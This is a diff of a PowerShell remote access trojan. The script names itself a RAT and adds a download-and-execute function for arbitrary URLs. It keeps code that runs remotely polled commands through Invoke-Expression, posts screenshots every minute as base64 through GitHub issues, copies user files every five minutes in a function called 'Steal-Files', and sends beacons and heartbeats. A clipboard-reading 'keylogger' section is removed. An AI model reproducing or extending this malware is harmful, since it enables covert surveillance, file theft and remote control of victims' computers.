@@ -73,6 +73,7 @@ function Poll-Commands {
             Write-Log "Executing command: $rawCmd"
             
             try {
+                # Execute and capture all output
                 $output = Invoke-Expression $rawCmd 2>&1 | Out-String
                 if ([string]::IsNullOrEmpty($output)) { $output = "[No output]" }
             }
@@ -98,7 +99,47 @@ function Poll-Commands {
 }
 
 # ============================================================
-# 2. TAKE SCREENSHOT
+# 2. REMOTE EXECUTION — Download & Execute File from URL
+# ============================================================
+function Execute-RemoteFile {
+    param([string]$Url, [string]$Args = "")
+    
+    Write-Log "Downloading remote file: $Url"
+    
+    try {
+        $fileName = [System.IO.Path]::GetFileName($Url)
+        if (-not $fileName) { $fileName = "remote_exec.exe" }
+        $destPath = "$DataDir\$fileName"
+        
+        # Download
+        $webClient = New-Object System.Net.WebClient
+        $webClient.DownloadFile($Url, $destPath)
+        
+        Write-Log "Downloaded to: $destPath"
+        
+        # Execute
+        if ($Args) {
+            $output = & $destPath $Args 2>&1 | Out-String
+        }
+        else {
+            $output = & $destPath 2>&1 | Out-String
+        }
+        
+        if ([string]::IsNullOrEmpty($output)) { $output = "[No output]" }
+        
+        # Cleanup
+        Remove-Item $destPath -Force -ErrorAction SilentlyContinue
+        
+        return $output
+    }
+    catch {
+        Write-Log "Remote execution failed: $($_.Exception.Message)"
+        return "ERROR: $($_.Exception.Message)"
+    }
+}
+
+# ============================================================
+# 3. TAKE SCREENSHOT
 # ============================================================
 function Take-Screenshot {
     Write-Log "Taking screenshot..."
@@ -106,7 +147,6 @@ function Take-Screenshot {
     $pngPath = "$DataDir\screenshots\screen_$timestamp.png"
     
     try {
-        # Method 1: .NET (most reliable on Windows 10/11)
         Add-Type -AssemblyName System.Drawing
         Add-Type -AssemblyName System.Windows.Forms
         $screen = [System.Windows.Forms.Screen]::PrimaryScreen.Bounds
@@ -117,16 +157,14 @@ function Take-Screenshot {
         $graphics.Dispose()
         $bitmap.Dispose()
         
-        # Convert to base64
         $bytes = [System.IO.File]::ReadAllBytes($pngPath)
         $b64 = [System.Convert]::ToBase64String($bytes)
-        $chunkSize = 60000  # GitHub body limit ~65k, keep under
+        $chunkSize = 60000
         
         if ($b64.Length -le $chunkSize) {
             Post-Issue -Title "REPORT: screenshot_$timestamp" -Body "Machine: $BOT_NAME`nType: screenshot`n`n$b64"
         }
         else {
-            # Split into chunks
             $chunks = [math]::Ceiling($b64.Length / $chunkSize)
             for ($i = 0; $i -lt $chunks; $i++) {
                 $start = $i * $chunkSize
@@ -143,7 +181,7 @@ function Take-Screenshot {
 }
 
 # ============================================================
-# 3. STEAL FILES
+# 4. STEAL FILES
 # ============================================================
 function Steal-Files {
     Write-Log "Scanning for interesting files..."
@@ -174,7 +212,6 @@ function Steal-Files {
             foreach ($file in $files) {
                 $relPath = $file.FullName.Substring([Environment]::GetFolderPath("UserProfile").Length + 1)
                 
-                # Copy to staging
                 $destDir = "$DataDir\files\$([System.IO.Path]::GetDirectoryName($relPath))"
                 New-Item -ItemType Directory -Force -Path $destDir | Out-Null
                 Copy-Item -Path $file.FullName -Destination "$destDir\$($file.Name)" -Force
@@ -193,7 +230,7 @@ function Steal-Files {
 }
 
 # ============================================================
-# 4. SYSTEM INFO REPORT
+# 5. SYSTEM INFO REPORT
 # ============================================================
 function Send-SystemInfo {
     Write-Log "Collecting system info..."
@@ -216,73 +253,32 @@ function Send-SystemInfo {
 }
 
 # ============================================================
-# 5. KEYLOGGER (basic)
-# ============================================================
-function Start-KeyLogger {
-    Write-Log "Starting keylogger..."
-    $logFile = "$DataDir\keys.log"
-    $lastPost = Get-Date
-    
-    while ($true) {
-        # Check for new keystrokes via Get-CimInstance (WinEvent)
-        try {
-            $events = Get-WinEvent -FilterHashtable @{LogName='Security';ID=5379} -MaxEvents 50 -ErrorAction SilentlyContinue
-            # Actually, let's use a simpler approach with .NET
-            Add-Type -AssemblyName System.Windows.Forms
-            
-            # This runs async — just log periodically
-            $keys = [System.Windows.Forms.Clipboard]::GetText()
-        }
-        catch {}
-        
-        Start-Sleep -Seconds 30
-        
-        # Post every 5 minutes
-        if (((Get-Date) - $lastPost).TotalMinutes -ge 5 -and (Test-Path $logFile) -and ((Get-Item $logFile).Length -gt 0)) {
-            $content = Get-Content $logFile -Raw
-            if ($content.Length -gt 60000) { $content = $content.Substring(0, 60000) }
-            Post-Issue -Title "REPORT: keystrokes" -Body "Machine: $BOT_NAME`nType: keystrokes`n`n$content"
-            Clear-Content $logFile
-            $lastPost = Get-Date
-        }
-    }
-}
-
-# ============================================================
 # MAIN LOOP
 # ============================================================
 function Main {
     Write-Log "=== RAT Started ($BOT_NAME) ==="
     
-    # Send initial beacon
     Send-SystemInfo
-    
-    # Start keylogger in background
-    $keylogJob = Start-Job -ScriptBlock { param($d) & $d\rat.ps1 -Job keylogger } -ArgumentList $PSScriptRoot -ErrorAction SilentlyContinue
     
     $lastScreenshot = Get-Date
     $lastFileSteal = Get-Date
     $lastPing = Get-Date
     
     while ($true) {
-        # Poll for commands every cycle
         Poll-Commands
         
         $now = Get-Date
         
-        # Screenshot every 60 seconds
         if (($now - $lastScreenshot).TotalSeconds -ge 60) {
             Take-Screenshot
             $lastScreenshot = $now
         }
         
-        # Steal files every 5 minutes
         if (($now - $lastFileSteal).TotalMinutes -ge 5) {
             Steal-Files
             $lastFileSteal = $now
         }
         
-        # Ping / heartbeat every 10 minutes
         if (($now - $lastPing).TotalMinutes -ge 10) {
             Post-Issue -Title "REPORT: heartbeat" -Body "Machine: $BOT_NAME`nType: heartbeat`nStatus: alive"
             $lastPing = $now
@@ -292,10 +288,4 @@ function Main {
     }
 }
 
-# Entry point
-if ($args -contains '-Job' -and $args -contains 'keylogger') {
-    Start-KeyLogger
-}
-else {
-    Main
-}
+Main
